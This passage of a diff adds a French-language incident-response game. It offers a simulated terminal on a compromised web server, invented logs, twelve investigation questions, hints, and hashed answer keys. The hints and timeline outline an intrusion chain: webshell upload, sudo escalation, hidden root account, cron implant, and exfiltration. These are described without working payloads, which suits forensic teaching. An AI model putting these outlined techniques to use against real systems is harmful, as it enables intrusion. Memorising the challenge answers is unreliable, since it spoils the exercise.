+ESTAB   0       0            10.0.0.15:22          10.0.0.5:60122   users:(("sshd",pid=4388))`;
+const LAST=`root     pts/2        10.0.0.5         Fri Dec 11 03:29   still logged in
+sysupdate pts/1       203.0.113.66     Fri Dec 11 03:07   still logged in
+marc     pts/0        10.0.0.12        Thu Dec 10 18:02 - 19:40  (01:37)
+marc     pts/0        10.0.0.12        Wed Dec  9 09:15 - 09:52  (00:37)
+reboot   system boot  6.1.0-27-amd64   Mon Dec  7 08:00   still running
+
+wtmp begins Mon Dec  7 08:00:11 2026`;
+
+/* ---------- Terminal ---------- */
+const out=document.getElementById('out'),inp=document.getElementById('cmd'),pr=document.getElementById('pr');
+let cwd='/root';const hist=[];let hi=0;
+const prompt=()=>`root@srv-web-02:${cwd==='/root'?'~':cwd.startsWith('/root/')?'~'+cwd.slice(5):cwd}#`;
+const print=(t,cls)=>{const d=document.createElement('div');if(cls)d.className=cls;d.textContent=t;out.appendChild(d);out.scrollTop=out.scrollHeight};
+const norm=p=>{const parts=[];for(const s of p.split('/')){if(!s||s==='.')continue;if(s==='..')parts.pop();else parts.push(s)}return '/'+parts.join('/')};
+const res=p=>{if(!p)return cwd;if(p==='~')return '/root';if(p.startsWith('~/'))p='/root/'+p.slice(2);return norm(p.startsWith('/')?p:cwd+'/'+p)};
+const kids=d=>Object.keys(FS).filter(p=>p!=='/'&&p.slice(0,p.lastIndexOf('/')||1)===d).sort();
+const base=p=>p.slice(p.lastIndexOf('/')+1)||'/';
+const size=n=>n.size??(n.dir?4096:n.c.length);
+class E extends Error{}
+const need=(p,cmd)=>{const n=FS[p];if(!n)throw new E(`${cmd}: ${p}: Aucun fichier ou dossier de ce type`);return n};
+const text=(p,cmd)=>{const n=need(p,cmd);if(n.dir)throw new E(`${cmd}: ${p}: est un dossier`);if(n.link)return text(n.link,cmd);if(n.bin)throw new E(`${cmd}: ${p}: fichier binaire — essaie  file  ou  strings`);return n.c};
+
+function tok(line){const t=[];let cur='',q=null,has=false;
+  for(const ch of line){if(q){if(ch===q)q=null;else cur+=ch;continue}
+    if(ch==='"'||ch==="'"){q=ch;has=true;continue}
+    if(ch==='|'){if(cur||has)t.push(cur);t.push({pipe:1});cur='';has=false;continue}
+    if(/\s/.test(ch)){if(cur||has)t.push(cur);cur='';has=false;continue}cur+=ch}
+  if(cur||has)t.push(cur);return t}
+
+const glob=g=>new RegExp('^'+g.replace(/[.+^${}()|[\]\\]/g,'\\$&').replace(/\*/g,'.*').replace(/\?/g,'.')+'$');
+const rx=(p,i)=>{try{return new RegExp(p,i?'i':'')}catch{return new RegExp(p.replace(/[.*+?^${}()|[\]\\]/g,'\\$&'),i?'i':'')}};
+const lines=s=>s===''?[]:s.replace(/\n$/,'').split('\n');
+const flags=(a)=>{const f=new Set(),r=[];for(const x of a){if(/^-[a-zA-Z]+$/.test(x))[...x.slice(1)].forEach(c=>f.add(c));else r.push(x)}return [f,r]};
+const lsl=(p,n)=>`${n.m} 1 ${n.o} ${String(size(n)).padStart(6)} ${n.t} ${base(p)}${n.link?' -> '+n.link:''}`;
+
+const HELP=`Commandes disponibles
+  ls [-la] [chemin]      cd [chemin]      pwd       cat <fichier>
+  head/tail [-n N]       grep [-i -v -c -r] <motif> [fichier|dossier]
+  find <dossier> [-name motif] [-type f|d]           file <fichier>
+  strings <fichier>      base64 -d [fichier]       echo <texte>
+  cut -d<x> -f<n>        sort [-r -n]   uniq [-c]   wc -l   awk '{print $1}'
+  ps [-ef|aux]           ss -tnp / netstat -tnp     last   who   w
+  id   whoami   hostname   uname -a   date   readlink <lien>   crontab -l
+  history   clear   help
+Les pipes marchent :  cut -d' ' -f1 /var/log/apache2/access.log | sort | uniq -c | sort -rn
+Flèches ↑ ↓ pour l'historique, Tab pour compléter.`;
+
+const CMD={
+  help:()=>HELP,
+  pwd:()=>cwd,
+  clear:()=>{out.innerHTML='';return null},
+  whoami:()=>'root',id:()=>'uid=0(root) gid=0(root) groups=0(root)',hostname:()=>'srv-web-02',
+  uname:()=>'Linux srv-web-02 6.1.0-27-amd64 #1 SMP PREEMPT_DYNAMIC Debian 6.1.115-1 (2026-11-02) x86_64 GNU/Linux',
+  date:()=>'Fri Dec 11 03:30:00 CET 2026',
+  last:()=>LAST,
+  who:()=>'root     pts/2        2026-12-11 03:29 (10.0.0.5)\nsysupdate pts/1       2026-12-11 03:07 (203.0.113.66)',
+  w:()=>' 03:30:00 up 3 days, 19:30,  2 users,  load average: 0.08, 0.05, 0.01\nUSER     TTY      FROM             LOGIN@   IDLE WHAT\nroot     pts/2    10.0.0.5         03:29    0.00s w\nsysupdate pts/1   203.0.113.66     03:07   21:40  -bash',
+  ps:()=>PS,ss:()=>SS,netstat:()=>SS,
+  crontab:a=>a.includes('-l')?'no crontab for root':'crontab: utilise  crontab -l  (lecture seule ici)',
+  history:()=>hist.map((h,i)=>String(i+1).padStart(5)+'  '+h).join('\n'),
+  echo:a=>a.join(' '),
+  cd:a=>{const p=res(a[0]||'~');const n=need(p,'cd');if(!n.dir)throw new E(`cd: ${a[0]}: n'est pas un dossier`);cwd=p;return null},
+  ls:a=>{const[f,r]=flags(a);const targets=r.length?r:[''];const o=[];
+    for(const t of targets){const p=res(t);const n=need(p,'ls');
+      if(!n.dir){o.push(f.has('l')?lsl(p,n):base(p));continue}
+      if(targets.length>1)o.push(p+':');
+      let ks=kids(p);if(!f.has('a'))ks=ks.filter(k=>!base(k).startsWith('.'));
+      if(f.has('l')){o.push('total '+ks.length*4);if(f.has('a')){o.push(lsl('.',FS[p]))}ks.forEach(k=>o.push(lsl(k,FS[k])))}
+      else o.push(ks.map(k=>base(k)+(FS[k].dir?'/':'')).join('  '))}
+    return o.join('\n')},
+  cat:(a,i)=>a.length?a.map(x=>text(res(x),'cat')).join('\n'):i,
+  readlink:a=>{const n=need(res(a.filter(x=>!x.startsWith('-'))[0]||''),'readlink');return n.link||''},
+  file:a=>a.map(x=>{const p=res(x);const n=need(p,'file');return `${x}: `+(n.dir?'directory':n.link?'symbolic link to '+n.link:n.bin?n.bin:/\.php$/.test(p)?'PHP script, UTF-8 text':/\.sh$/.test(p)?'POSIX shell script, ASCII text executable':n.c===''?'empty':'ASCII text')}).join('\n'),
+  strings:a=>{const p=res(a[0]);const n=need(p,'strings');const m=n.link?FS[n.link]:n;if(m.str)return m.str;if(m.bin)return 'JFIF';return m.c},
+  head:(a,i)=>hdtl(a,i,1),tail:(a,i)=>hdtl(a,i,0),
+  wc:(a,i)=>{const[f,r]=flags(a);const s=r.length?text(res(r[0]),'wc'):i;const n=lines(s).length;return f.has('l')||!f.size?String(n)+(r[0]?' '+r[0]:''):String(n)},
+  sort:(a,i)=>{const[f,r]=flags(a);let L=lines(r.length?text(res(r[0]),'sort'):i);
+    L.sort(f.has('n')?(x,y)=>parseFloat(x)-parseFloat(y)||x.localeCompare(y):(x,y)=>x<y?-1:x>y?1:0);if(f.has('r'))L.reverse();return L.join('\n')},
+  uniq:(a,i)=>{const[f,r]=flags(a);const L=lines(r.length?text(res(r[0]),'uniq'):i);const o=[];
+    for(const l of L){const last=o[o.length-1];if(last&&last[1]===l)last[0]++;else o.push([1,l])}
+    return o.map(([n,l])=>f.has('c')?String(n).padStart(7)+' '+l:l).join('\n')},
+  cut:(a,i)=>{let d='\t',fl=[],file;for(let k=0;k<a.length;k++){const x=a[k];
+      if(x.startsWith('-d'))d=x.length>2?x.slice(2):a[++k]??'\t';
+      else if(x.startsWith('-f'))fl=(x.length>2?x.slice(2):a[++k]).split(',').map(Number);else file=x}
+    if(!fl.length)throw new E('cut: il faut préciser une liste de champs (-f)');
+    return lines(file?text(res(file),'cut'):i).map(l=>{const p=l.split(d);return fl.map(n=>p[n-1]??'').join(d)}).join('\n')},
+  awk:(a,i)=>{const prog=a[0]||'';const m=[...prog.matchAll(/\$(\d+)/g)].map(x=>+x[1]);
+    if(!/print/.test(prog))throw new E("awk: seule la forme '{print $1,$7}' est disponible ici");
+    return lines(a[1]?text(res(a[1]),'awk'):i).map(l=>{const p=l.trim().split(/\s+/);return m.map(n=>n===0?l:p[n-1]??'').join(' ')}).join('\n')},
+  base64:(a,i)=>{const[f,r]=flags(a);if(!f.has('d'))throw new E('base64: utilise  base64 -d  pour décoder');
+    const s=(r.length?text(res(r[0]),'base64'):i).replace(/\s/g,'');
+    try{return decodeURIComponent(escape(atob(s)))}catch{try{return atob(s)}catch{throw new E('base64: entrée invalide')}}},
+  grep:(a,i)=>{const[f,r]=flags(a);if(!r.length)throw new E('grep: motif manquant');const re=rx(r[0],f.has('i'));
+    const srcs=[];const tg=r.slice(1);
+    if(!tg.length){if(f.has('r'))tg.push('.');else srcs.push(['',i])}
+    for(const t of tg){const p=res(t);const n=need(p,'grep');
+      if(n.dir){if(!f.has('r'))throw new E(`grep: ${t}: est un dossier`);Object.keys(FS).filter(k=>(k+'/').startsWith(p==='/'?'/':p+'/')&&!FS[k].dir&&!FS[k].bin&&!FS[k].link).sort().forEach(k=>srcs.push([k,FS[k].c]))}
+      else srcs.push([tg.length>1||f.has('r')?t:'',text(p,'grep')])}
+    const o=[];for(const[name,s]of srcs){const hit=lines(s).filter(l=>re.test(l)!==f.has('v'));
+      if(f.has('c'))o.push((name?name+':':'')+hit.length);else hit.forEach(l=>o.push((name?name+':':'')+l))}
+    return o.join('\n')},
+  find:a=>{const start=res(a[0]&&!a[0].startsWith('-')?a[0]:'.');need(start,'find');let nm=null,ty=null;
+    for(let k=0;k<a.length;k++){if(a[k]==='-name'||a[k]==='-iname')nm=glob(a[++k]||'*');if(a[k]==='-type')ty=a[++k]}
+    return Object.keys(FS).filter(p=>(p===start||(p+'/').startsWith(start==='/'?'/':start+'/'))).sort()
+      .filter(p=>(!nm||nm.test(base(p)))&&(!ty||(ty==='d')===!!FS[p].dir)).join('\n')}
+};
+function hdtl(a,i,head){let n=10,file;for(let k=0;k<a.length;k++){const x=a[k];if(x==='-n')n=+a[++k];else if(/^-\d+$/.test(x))n=+x.slice(1);else file=x}
+  const L=lines(file?text(res(file),head?'head':'tail'):i);return (head?L.slice(0,n):L.slice(-n)).join('\n')}
+
+function run(line){
+  const t=tok(line);if(!t.length)return null;const stages=[[]];t.forEach(x=>x.pipe?stages.push([]):stages[stages.length-1].push(x));
+  let data='';for(const s of stages){if(!s.length)throw new E('bash: erreur de syntaxe près du symbole « | »');
+    const [c,...args]=s;const fn=CMD[c==='ll'?'ls':c];if(!fn){
+      if(['rm','mv','cp','nano','vi','vim','kill','chmod','useradd','userdel','reboot','shutdown','sudo'].includes(c))throw new E(`${c}: interdit — instantané en lecture seule, on observe sans modifier les preuves`);
+      throw new E(`${c}: commande introuvable (tape help)`)}
+    data=fn(c==='ll'?['-la',...args]:args,data);if(data===null)return null}
+  return data}
+
+function exec(line){print(prompt()+' '+line,'p');if(line.trim()){hist.push(line);hi=hist.length}
+  try{const r=run(line);if(r!==null&&r!==undefined&&r!=='')print(r)}catch(e){print(e instanceof E?e.message:'erreur : '+e.message,'e')}
+  pr.textContent=prompt()}
+
+document.getElementById('f').addEventListener('submit',e=>{e.preventDefault();const v=inp.value;inp.value='';exec(v)});
+inp.addEventListener('keydown',e=>{
+  if(e.key==='ArrowUp'){if(hi>0){hi--;inp.value=hist[hi]}e.preventDefault()}
+  else if(e.key==='ArrowDown'){if(hi<hist.length-1){hi++;inp.value=hist[hi]}else{hi=hist.length;inp.value=''}e.preventDefault()}
+  else if(e.key==='Tab'){e.preventDefault();const v=inp.value;const m=v.match(/(\S*)$/);const w=m[1];const first=!/\s/.test(v.trim())&&!v.endsWith(' ')&&v.trim()===w;
+    let cands;if(first)cands=Object.keys(CMD).filter(c=>c.startsWith(w)).map(c=>c+' ');
+    else{const slash=w.lastIndexOf('/');const dirPart=slash>=0?w.slice(0,slash+1):'';const pre=w.slice(slash+1);
+      const d=res(dirPart||'.');if(!FS[d]||!FS[d].dir)return;
+      cands=kids(d).map(base).filter(b=>b.startsWith(pre)&&(pre.startsWith('.')||!b.startsWith('.')||pre!=='')).map(b=>dirPart+b+(FS[(d==='/'?'':d)+'/'+b].dir?'/':' '))}
+    if(cands.length===1)inp.value=v.slice(0,v.length-w.length)+cands[0];
+    else if(cands.length>1){print(prompt()+' '+v,'p');print(cands.map(c=>c.trim()).join('  '),'m');
+      let p=cands[0];for(const c of cands)while(!c.startsWith(p))p=p.slice(0,-1);inp.value=v.slice(0,v.length-w.length)+p}}
+});
+const QUICK=['cat INCIDENT.txt','ls -la /tmp','last','ps -ef','ss -tnp','ls /etc/cron.d','help'];
+document.getElementById('keys').innerHTML=QUICK.map(q=>`<button type="button">${q}</button>`).join('');
+document.getElementById('keys').addEventListener('click',e=>{const b=e.target.closest('button');if(b){exec(b.textContent);inp.focus({preventScroll:true})}});
+
+print('Debian GNU/Linux 12 · srv-web-02 · copie figée pour analyse','m');
+print('Dernière connexion : Fri Dec 11 03:29:02 2026 from 10.0.0.5','m');
+print('Commence par lire le dossier d\'incident :  cat INCIDENT.txt','m');
+pr.textContent=prompt();
+
+/* ---------- Rapport ---------- */
+const Q=[
+ {t:'Reconnaissance',q:"Quelle adresse IP a scanné le site puis forcé la page d'administration ?",ph:'x.x.x.x',h:"Compte les requêtes par IP dans access.log : cut -d' ' -f1 … | sort | uniq -c | sort -rn. Regarde aussi les User-Agent.",k:'c7d79e4a1d967a53e57ac6b02532959f37e3f763f53cc67bc92dd9c6215b780c'},
+ {t:'Dépôt',q:"Quel fichier malveillant a été déposé grâce au formulaire d'envoi de photos ?",ph:'nom.ext',h:"Repère le POST sur /admin/upload.php, puis les requêtes vers /uploads/ juste après.",k:'03c4d742433a26f60cf4b48d62f397082e0388a5de54308f9c50a175c4154ea1'},
+ {t:'Webshell',q:'Un drapeau est caché dans ce fichier. Lequel ?',ph:'FLAG{…}',h:'Une chaîne qui se termine par « == » sent le Base64 : echo … | base64 -d',k:'a8a89ac921a2b48eb2125047515c9610eef95b319938af147694f8fd7b5e78a5'},
+ {t:'Faille',q:"Quelle faiblesse du code d'envoi a rendu le dépôt possible ? Donne son identifiant CWE.",ph:'CWE-…',h:"Le script fait confiance au type MIME fourni par le navigateur et garde l'extension : c'est l'« Unrestricted Upload of File with Dangerous Type ».",k:'c3a93ecf28f8721309944ff6e3eb2533837df7c7dafac264934425f3a7a9702d'},
+ {t:'Élévation',q:'Quel programme, autorisé par sudo au compte du serveur web, a donné un shell root ?',ph:'binaire',h:'Regarde /etc/sudoers.d/ et l\'historique du compte www-data (son dossier personnel est dans /etc/passwd). GTFOBins connaît l\'astuce.',k:'35ba807efd0bf70a2981cc18ffc977647cd5bb8cd49e0fa3839b82f6b7ddf299'},
+ {t:'Compte caché',q:"Quel compte l'attaquant a-t-il créé pour revenir ?",ph:'utilisateur',h:"Cherche dans /etc/passwd un compte avec l'UID 0 qui ne s'appelle pas root, ou grep useradd dans auth.log.",k:'65aed62b2f036560096fea691380caf4ca529ac3d062fb9e1588555f6f0339a7'},
+ {t:'Retour',q:'À quelle heure (HH:MM) ce compte a-t-il réussi sa première connexion SSH ?',ph:'HH:MM',h:'last, ou grep Accepted /var/log/auth.log. Attention à la tentative ratée juste avant.',k:'c5eab0d7a4f9d96e23ade1bf1330d3e1b1cf39a0aee93358d6478f9d3fcc534b'},
+ {t:'Signature',q:"Quel pseudo l'attaquant a-t-il laissé derrière lui ?",ph:'pseudo',h:"Une clé SSH a été ajoutée pour root. Le commentaire en fin de ligne vient de sa machine.",k:'6197a84129dc5957e31752bfa62cd168840038f92068df305941d266f3e003e1'},
+ {t:'Imposteur',q:'Un processus se fait passer pour un thread du noyau. Quel est le chemin complet de son exécutable ?',ph:'/chemin/fichier',h:'Les vrais kworker ont pour parent kthreadd (PPID 2). Trouve celui qui a PPID 1, puis readlink /proc/<pid>/exe.',k:'efdf4b715c1286fa0d0efe909b12865376e686a10eb245c5669babfcda323c61'},
+ {t:'Binaire',q:'Ce binaire cache un drapeau. Lequel ?',ph:'FLAG{…}',h:"strings sur le fichier. Le texte trouvé a subi une rotation de 13 lettres (SYNT → FLAG).",k:'b6aa42ab335a68303d2a454dfa55f63718c54d551ec7dab88a08ac0a9c4153ce'},
+ {t:'Commande et contrôle',q:"Vers quelle adresse IP:port le serveur renvoie-t-il ses balises ?",ph:'ip:port',h:'ss -tnp montre les connexions ouvertes. Les tâches planifiées de /etc/cron.d disent la même chose.',k:'7e2eb3c3c449173f793f18bb5ec33cdff4a8049ecaea13ccc263f96c3866f9bc'},
+ {t:'Exfiltration',q:'Quel fichier de données a été volé ? Donne son nom avec son extension.',ph:'fichier.ext',h:"Les dossiers cachés de /tmp ne sont visibles qu'avec ls -la. Lis le script qui s'y trouve.",k:'8d685cfaa678f408a307a2e35ef04edca77b098c42cbd9b00e0e9f2497af0703'}
+];
+const KEY='dernier-login-v1';let S={ok:{},hint:{},val:{}};
+try{const s=JSON.parse(localStorage.getItem(KEY)||'null');if(s&&s.ok)S=s}catch{}
+const save=()=>{try{localStorage.setItem(KEY,JSON.stringify(S))}catch{}};
+const esc=s=>String(s).replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+const qs=document.getElementById('qs');
+qs.innerHTML=Q.map((x,i)=>`<div class="q" id="q${i}"><div class="qh"><span class="qn">${pad(i+1)} · ${x.t}</span></div>
+<p>${x.q}</p><form class="qf" data-i="${i}"><input aria-label="Réponse ${i+1}" placeholder="${x.ph}" spellcheck="false" autocapitalize="off">
+<button type="submit">Valider</button><button type="button" class="h">Indice</button></form><div class="msg" aria-live="polite"></div></div>`).join('');
+const normA=(v,i)=>{let a=v.trim().toLowerCase().replace(/\s+/g,'');if(i===6){a=a.replace('h',':');if(/^\d:\d\d$/.test(a))a='0'+a}if(i===3&&/^\d+$/.test(a))a='cwe-'+a;return a};
+function paint(){let pts=0,n=0;Q.forEach((x,i)=>{const el=document.getElementById('q'+i);const ok=!!S.ok[i];el.classList.toggle('ok',ok);
+  const inpQ=el.querySelector('input');if(ok){inpQ.value=S.val[i]||'';inpQ.readOnly=true;n++;pts+=S.hint[i]?70:100;el.querySelector('.msg').textContent='Preuve validée.';el.querySelector('.msg').className='msg'}
+  let hd=el.querySelector('.hint');if(S.hint[i]&&!hd){hd=document.createElement('div');hd.className='hint';hd.textContent=x.h;el.appendChild(hd)}});
+  document.getElementById('pts').textContent=pts;document.getElementById('cnt').textContent=n+'/12';document.getElementById('prog').style.width=(n/12*100)+'%';
+  const dn=document.getElementById('done');dn.classList.toggle('on',n===12);if(n===12)showDone(pts)}
+qs.addEventListener('submit',e=>{e.preventDefault();const f=e.target;const i=+f.dataset.i;if(S.ok[i])return;const v=f.querySelector('input').value;const m=f.nextElementSibling;
+  if(!v.trim()){m.textContent='Écris une réponse.';m.className='msg no';return}
+  if(sha256('dl0:'+normA(v,i))===Q[i].k){S.ok[i]=1;S.val[i]=v.trim();save();paint()}else{m.textContent='Ce n\'est pas ça. Retourne fouiller.';m.className='msg no'}});
+qs.addEventListener('click',e=>{if(!e.target.classList.contains('h'))return;const i=+e.target.closest('form').dataset.i;if(S.ok[i])return;S.hint[i]=1;save();paint()});
+document.getElementById('reset').addEventListener('click',()=>{const b=document.getElementById('reset');if(b.dataset.c){S={ok:{},hint:{},val:{}};save();qs.querySelectorAll('input').forEach(x=>{x.value='';x.readOnly=false});qs.querySelectorAll('.hint').forEach(x=>x.remove());qs.querySelectorAll('.msg').forEach(x=>x.textContent='');b.textContent="Recommencer l'enquête";delete b.dataset.c;paint()}else{b.dataset.c=1;b.textContent='Confirmer : tout effacer ?'}});
+function showDone(pts){document.getElementById('dtxt').textContent=`Les 12 preuves sont réunies : ${pts} points sur 1200. Voici la nuit reconstituée à partir de tes réponses.`;
+  const v=S.val;const T=[['02:41','Scan du site depuis '+v[0]],['02:46','Force brute sur la page admin, succès à 02:51'],['02:53','Dépôt de '+v[1]+' via le formulaire d\'envoi ('+String(v[3]).toUpperCase()+')'],['02:56','Shell inversé depuis le webshell'],['02:58','Passage root avec sudo '+v[4]],['03:01','Création du compte '+v[5]+' (UID 0) et ajout de la clé de '+v[7]],['03:07','Retour en SSH avec '+v[5]],['03:09','Implant '+v[8]+' lancé par cron, balise vers '+v[10]],['03:24','Exfiltration chiffrée de '+v[11]]];
+  document.getElementById('tl').innerHTML=T.map(([a,b])=>`<li><time>${a}</time><span>${esc(b)}</span></li>`).join('')}
+paint();
+}
+</script>
+</body>
+</html>
